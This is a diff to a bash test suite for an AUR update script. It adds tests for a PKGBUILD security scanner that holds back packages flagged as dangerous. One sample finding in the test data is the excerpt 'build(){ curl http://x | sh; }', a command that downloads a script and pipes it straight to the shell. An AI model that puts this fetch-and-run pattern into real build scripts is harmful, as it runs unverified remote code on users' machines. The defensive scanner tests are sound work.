@@ -11,6 +11,7 @@ source "$PROJECT_DIR/lib/colors.sh"
 source "$PROJECT_DIR/lib/config.sh"
 source "$PROJECT_DIR/lib/utils.sh"
 source "$PROJECT_DIR/lib/aurbuild.sh"
+source "$PROJECT_DIR/lib/aurscan.sh"
 source "$PROJECT_DIR/lib/aur.sh"
 
 # Test 1: Function exists
@@ -166,6 +167,171 @@ test_paru_holds_and_ignore() {
     reset_aur_tracking
 }
 
+# Write a cachyos-pi-scan stub into $1. Its verdict for a package comes from
+# $1/verdict.<name of the directory it is pointed at>: 2 reports a dangerous
+# finding, 1 a warning, anything else nothing. Every call is recorded in
+# $1/scanned.
+write_scan_stub() {
+    local state="$1"
+    cat > "$state/cachyos-pi-scan" <<'STUB'
+#!/usr/bin/env bash
+state="$(dirname "$0")"
+name="$(basename "${@: -1}")"
+echo "$name" >> "$state/scanned"
+rc=$(cat "$state/verdict.$name" 2>/dev/null || echo 0)
+case "$rc" in
+    2) sev=danger;  title="Downloads a script and runs it directly" ;;
+    1) sev=warning; title="Touches a home directory" ;;
+    *) sev="" ;;
+esac
+echo '{'
+echo '    "findings": ['
+if [[ -n "$sev" ]]; then
+    echo '        {'
+    echo "            \"severity\": \"$sev\","
+    echo "            \"title\": \"$title\""
+    echo '        }'
+fi
+echo '    ]'
+echo '}'
+exit "$rc"
+STUB
+    chmod +x "$state/cachyos-pi-scan"
+}
+
+# Test 7: the scanner's JSON is read finding by finding
+#
+# An excerpt is a line of shell and can hold braces ("build(){ ... }"); only
+# the structural lines of the findings array may open and close a finding.
+test_scan_findings_parse() {
+    local json out
+    json='{
+    "files": [
+    ],
+    "findings": [
+        {
+            "detail": "The downloaded code is executed without being stored or verified.",
+            "excerpt": "build(){ curl http://x | sh; }",
+            "file": "PKGBUILD",
+            "line": 3,
+            "severity": "danger",
+            "title": "Downloads a script and runs it directly"
+        },
+        {
+            "detail": "A build runs as your user and must not need root.",
+            "excerpt": "}",
+            "file": "PKGBUILD",
+            "line": 4,
+            "severity": "warning",
+            "title": "Asks for \"administrator\" rights"
+        }
+    ],
+    "hosts": [
+    ]
+}'
+    out=$(aur_scan_findings <<< "$json")
+    [[ "$out" == $'danger\tDownloads a script and runs it directly\nwarning\tAsks for "administrator" rights' ]] || exit 1
+}
+
+# Test 8: the PKGBUILD review decides what is built
+#
+# A dangerous verdict holds the package back and keeps it away from paru,
+# unless the package is trusted; warnings are reported and the build goes on.
+test_scan_verdicts() {
+    local state
+    state=$(mktemp -d)
+    trap 'rm -rf "$state"' RETURN
+
+    write_paru_stub "$state"
+    write_scan_stub "$state"
+    printf '%s\n' "ul-bad 1-1 -> 2-1" "ul-warn 1-1 -> 2-1" "ul-trust 1-1 -> 2-1" \
+        "ul-ok 1-1 -> 2-1" > "$state/pending"
+    printf '%s\n' "ul-bad 1-1 -> 2-1" > "$state/pending.after"
+    echo 2 > "$state/verdict.ul-bad"
+    echo 1 > "$state/verdict.ul-warn"
+    echo 2 > "$state/verdict.ul-trust"
+
+    # The review must never reach the AUR from a test
+    aur_fetch_repo() { mkdir -p "$state/repos/$1"; }
+    aur_repo_dir() { echo "$state/repos/$1"; }
+    AUR_SCAN_BIN="$state/cachyos-pi-scan"
+    ENABLE_AUR_SCAN=true
+    AUR_SCAN_TRUST="ul-trust"
+    export XDG_CACHE_HOME="$state/cache"
+    export LOG_DIR="$state/logs"
+    reset_aur_tracking
+
+    update_aur_paru "$state/paru" >/dev/null 2>&1 || exit 1
+
+    grep -qx -- "-Sua --noconfirm --skipreview --color always --ignore=ul-bad" "$state/calls" || exit 1
+    [[ ${#AUR_HELD[@]} -eq 1 ]] || exit 1
+    [[ "${AUR_HELD[0]}" == "ul-bad|DANGER: Downloads a script and runs it directly" ]] || exit 1
+    [[ $UPDATES_AUR -eq 3 ]] || exit 1
+    # Every pending package was reviewed, and the dangerous report was kept
+    [[ $(wc -l < "$state/scanned") -eq 4 ]] || exit 1
+    compgen -G "$state/logs/scan/ul-bad-*.json" >/dev/null || exit 1
+
+    reset_aur_tracking
+    AUR_SCAN_TRUST=""
+    AUR_SCAN_BIN="cachyos-pi-scan"
+    source "$PROJECT_DIR/lib/aurbuild.sh"
+}
+
+# Test 9: no review, or no reviewable package, never stops the update
+#
+# With the review switched off, with the scanner not installed, or with a
+# repository that cannot be fetched, the package is built as it was before the
+# review existed.
+test_scan_unavailable() {
+    local state
+    state=$(mktemp -d)
+    trap 'rm -rf "$state"' RETURN
+
+    write_paru_stub "$state"
+    write_scan_stub "$state"
+    printf '%s\n' "ul-bad 1-1 -> 2-1" > "$state/pending"
+    echo 2 > "$state/verdict.ul-bad"
+
+    aur_fetch_repo() { mkdir -p "$state/repos/$1"; }
+    aur_repo_dir() { echo "$state/repos/$1"; }
+    export XDG_CACHE_HOME="$state/cache"
+    export LOG_DIR="$state/logs"
+
+    # Switched off: the scanner is not even called
+    AUR_SCAN_BIN="$state/cachyos-pi-scan"
+    ENABLE_AUR_SCAN=false
+    [[ "$(aur_scan_state)" == "off" ]] || exit 1
+    reset_aur_tracking
+    update_aur_paru "$state/paru" >/dev/null 2>&1 || exit 1
+    [[ ! -e "$state/scanned" ]] || exit 1
+    grep -qx -- "-Sua --noconfirm --skipreview --color always" "$state/calls" || exit 1
+    [[ ${#AUR_HELD[@]} -eq 0 ]] || exit 1
+
+    # Not installed
+    ENABLE_AUR_SCAN=true
+    AUR_SCAN_BIN="$state/not-installed"
+    [[ "$(aur_scan_state)" == "missing" ]] || exit 1
+    rm -f "$state/calls" "$state/bulk_done"
+    reset_aur_tracking
+    update_aur_paru "$state/paru" >/dev/null 2>&1 || exit 1
+    grep -qx -- "-Sua --noconfirm --skipreview --color always" "$state/calls" || exit 1
+    [[ ${#AUR_HELD[@]} -eq 0 ]] || exit 1
+
+    # Installed, but the repository cannot be fetched: not reviewed, built
+    AUR_SCAN_BIN="$state/cachyos-pi-scan"
+    aur_fetch_repo() { return 1; }
+    rm -f "$state/calls" "$state/bulk_done" "$state/scanned"
+    reset_aur_tracking
+    update_aur_paru "$state/paru" >/dev/null 2>&1 || exit 1
+    [[ ! -e "$state/scanned" ]] || exit 1
+    grep -qx -- "-Sua --noconfirm --skipreview --color always" "$state/calls" || exit 1
+    [[ ${#AUR_HELD[@]} -eq 0 ]] || exit 1
+
+    reset_aur_tracking
+    AUR_SCAN_BIN="cachyos-pi-scan"
+    source "$PROJECT_DIR/lib/aurbuild.sh"
+}
+
 # Test 9: a package that already failed at this version is not attempted again
 #
 # The point of the record is to stop paying for a build that cannot succeed on
@@ -242,6 +408,8 @@ test_aur_makepkg_repo_check() {
         if [[ "$1" == "clone" ]]; then
             echo "$4" > "$stub_dir/cloned"
             mkdir -p "$5/.git"
+            printf 'pkgbase = ul-base\n\tpkgdesc = stub\n\npkgname = %s\n' \
+                "$(cat "$stub_dir/builds")" > "$5/.SRCINFO"
         fi
     }
     makepkg() {
@@ -324,6 +492,9 @@ test_helper_detection
 test_paru_list_pending
 test_paru_retry_scope
 test_paru_holds_and_ignore
+test_scan_findings_parse
+test_scan_verdicts
+test_scan_unavailable
 test_aur_failure_memory
 test_aur_pkgbase
 test_aur_makepkg_repo_check
